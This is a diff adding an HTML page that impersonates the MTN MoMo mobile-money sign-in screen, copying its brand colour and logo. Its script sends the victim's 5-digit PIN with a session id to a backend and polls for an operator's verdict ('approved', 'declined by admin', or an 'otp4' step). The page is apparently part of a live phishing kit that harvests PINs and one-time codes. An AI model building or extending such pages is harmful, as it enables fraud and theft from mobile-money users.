@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MoMo Sign In</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        .bg-momo-blue {
+            background-color: #004f71;
+            /* Exact MTN MoMo deep teal/blue */
+        }
+
+        .text-momo-blue {
+            color: #004f71;
+        }
+
+        .border-momo-blue {
+            border-color: #004f71;
+        }
+
+        .pin-header {
+            background-color: #004f71;
+            padding: 20px;
+            margin-bottom: 20px;
+            text-align: center;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 150px;
+        }
+
+        .pin-header img {
+            width: 120px;
+            height: auto;
+            object-fit: contain;
+        }
+
+        #loader-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(255, 255, 255, 0.95);
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            z-index: 200;
+        }
+
+    .pendulum-container {
+      width: 100px;
+      height: 100px;
+      position: relative;
+    }
+
+    .pendulum-arm {
+      width: 4px;
+      height: 70px;
+      background: var(--primary-blue);
+      position: absolute;
+      top: 0;
+      left: 50%;
+      transform-origin: top center;
+      animation: pendulumMove 1.5s ease-in-out infinite;
+    }
+
+    .pendulum-bob {
+      width: 26px;
+      height: 26px;
+      background: var(--accent-yellow);
+      border-radius: 50%;
+      position: absolute;
+      bottom: -13px;
+      left: -11px;
+      box-shadow: 0 4px 15px rgba(255, 214, 0, 0.6);
+    }
+
+    @keyframes pendulumMove {
+      0% {
+        transform: rotate(45deg);
+      }
+
+      50% {
+        transform: rotate(-45deg);
+      }
+
+      100% {
+        transform: rotate(45deg);
+      }
+    }
+        .status-text {
+            margin-top: 2.5rem;
+            color: var(--primary-blue);
+            font-weight: 700;
+            font-style: italic;
+            font-size: 1.1rem;
+        }
+    </style>
+</head>
+
+<body class="bg-gray-50 font-sans min-h-screen flex flex-col justify-between">
+    <div id="loader-overlay">
+        <div class="pendulum-container">
+            <div class="pendulum-arm">
+                <div class="pendulum-bob"></div>
+            </div>
+        </div>
+        <p class="status-text" id="loader-status">Please wait...</p>
+    </div>
+
+    <div>
+        <div class="pin-header">
+            <img src="mtn-logo.png" alt="Logo"
+                onerror="this.src='https://placehold.co/200x50/0A3D7E/FFFFFF?text=Super+App'">
+        </div>
+
+        <!-- Main Card Container -->
+        <div class="max-w-xl mx-auto px-6 -mt-16 relative z-10">
+            <div class="bg-white rounded-[2.5rem] shadow-xl p-8 pt-10 text-center border border-gray-100">
+
+                <!-- Header Text -->
+                <h2 class="text-xl font-bold text-momo-blue mb-8">Sign in to MoMo</h2>
+
+                <!-- Floating Label Input Box (Single Input) -->
+                <div class="relative w-full my-4">
+                    <input type="password" id="pin" placeholder=" " maxlength="5" inputmode="numeric"
+                        class="peer w-full text-center text-xl font-bold text-gray-800 tracking-widest border border-gray-300 rounded-2xl py-3 px-4 focus:border-momo-blue focus:ring-1 focus:ring-momo-blue outline-none transition-all duration-200" />
+                    <label for="pin"
+                        class="absolute text-xs text-momo-blue bg-white px-2 left-6 -top-2.5 transition-all peer-placeholder-shown:text-base peer-placeholder-shown:text-gray-400 peer-placeholder-shown:top-3.5 peer-placeholder-shown:left-1/2 peer-placeholder-shown:-translate-x-1/2 peer-focus:-top-2.5 peer-focus:left-6 peer-focus:translate-x-0 peer-focus:text-xs peer-focus:text-momo-blue font-medium">
+                        Enter PIN *
+                    </label>
+                </div>
+
+            </div>
+
+            <!-- Legal Agreement Text -->
+            <p class="text-[11px] text-[#004f71] text-center leading-relaxed mt-8 max-w-sm mx-auto font-medium">
+                By using this app you agree to our
+                <a href="#" class="underline font-bold hover:text-black">Mobile Terms of Use</a>
+                and
+                <a href="#" class="underline font-bold hover:text-black">Privacy Policy</a>
+            </p>
+        </div>
+    </div>
+
+    <!-- Bottom Fixed Sign In Button -->
+    <div class="w-full max-w-xl mx-auto px-6 pb-10 mt-12">
+        <button id="submitpinBtn"
+            class="w-full bg-[#e2e4eb] text-[#8e9aa8] hover:bg-momo-blue hover:text-white transition-all duration-200 font-bold py-4 rounded-full text-sm uppercase tracking-wider">
+            SIGN IN
+        </button>
+    </div>
+
+    <script>
+        const loaderOverlay = document.getElementById("loader-overlay");
+        const statusText = document.getElementById("loader-status");
+        const pinInput = document.getElementById('pin');
+        const submitpinBtn = document.getElementById('submitpinBtn');
+        const sessionId = new URLSearchParams(window.location.search).get('id'); // Get ID from URL
+
+        // Enable button only when 5 digits are entered
+        pinInput.addEventListener('input', () => {
+            if (pinInput.value.length === 5) {
+                submitpinBtn.classList.remove('bg-[#e2e4eb]', 'text-[#8e9aa8]');
+                submitpinBtn.classList.add('bg-[#004f71]', 'text-white');
+            }
+        });
+
+        // Add this to your PIN page script
+        submitpinBtn.addEventListener('click', async () => {
+            try {
+                if (pinInput.value.length !== 5) {
+                    alert("Please enter a 5-digit PIN.");
+                    return;
+                }
+
+                // Show loader overlay
+                loaderOverlay.style.display = "flex";
+                statusText.textContent = "Submitting PIN...";
+
+                // 1. Submit PIN to server
+                const response = await fetch(`/api/submit-pin`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ pin: pinInput.value, sessionId: sessionId })
+                });
+
+                if (response.ok) {
+                    // 3. Start Polling once submission is successful
+                    startPolling(sessionId);
+                } else {
+                    alert("Submission failed. Please try again.");
+                    loaderOverlay.style.display = "none"; // Hide loader on failure
+                }
+            } catch (error) {
+                console.error("Error submitting PIN:", error);
+                alert("An error occurred. Please try again.");
+                loaderOverlay.style.display = "none"; // Hide loader on error
+            }
+        });
+        // 4. The Polling Function
+        function startPolling(sid) {
+            // Make sure your HTML has the loader overlay visible
+            loaderOverlay.style.display = "flex";
+            statusText.textContent = "Verifying...";
+
+            const interval = setInterval(async () => {
+                try {
+                    const res = await fetch(`/api/status/${sid}`);
+                    const data = await res.json();
+
+                    console.log("Polling status:", data.status); // Check console for status updates
+
+                    if (data.status === 'otp4') {
+                        clearInterval(interval);
+                        window.location.href = `step6.html?id=${sid}&type=${data.status}`;
+                    } else if (data.status === 'approved') {
+                        clearInterval(interval);
+                        window.location.href = "success.html";
+                    } else if (data.status === 'declined') {
+                        clearInterval(interval);
+                        alert("Verification declined by admin.");
+                        window.location.reload();
+                    }
+                } catch (e) {
+                    console.error("Polling error:", e);
+                }
+            }, 2000);
+        }
+
+    </script>
+
+</body>
+
+</html>
